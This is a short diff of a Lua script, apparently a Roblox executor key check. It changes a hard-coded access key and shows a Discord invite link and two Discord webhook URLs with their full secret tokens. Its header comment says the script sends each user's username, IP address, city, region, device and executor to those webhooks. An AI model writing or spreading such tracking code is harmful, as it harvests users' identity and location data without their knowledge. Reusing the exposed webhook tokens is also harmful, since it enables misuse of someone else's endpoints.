@@ -4,7 +4,7 @@
 -- Sends username, IP, city, region, device & executor to webhook
 -- ==========================================================
 
-local CORRECT_KEY = "pietro321"
+local CORRECT_KEY = "pinto321"
 local DISCORD_LINK = "https://discord.gg/ea3hfYwA9q"
 local WEBHOOK_SUCCESS = "https://discord.com/api/webhooks/1528825667255271454/EEm8B5ALJz1oHVOCDW43IqKjxQN3_kZ7Zstx09T0AC0AvhYjsJjyKiGs-FL7_rnw8-C1"
 local WEBHOOK_FAILURE = "https://discord.com/api/webhooks/1528825804039913502/PyhV4Mh55ygHwmBteLlG5nf0Ce9bXiiBljMBBOEo3WpGktY1OwJJnIzGqJ-FUfilBCfJ"
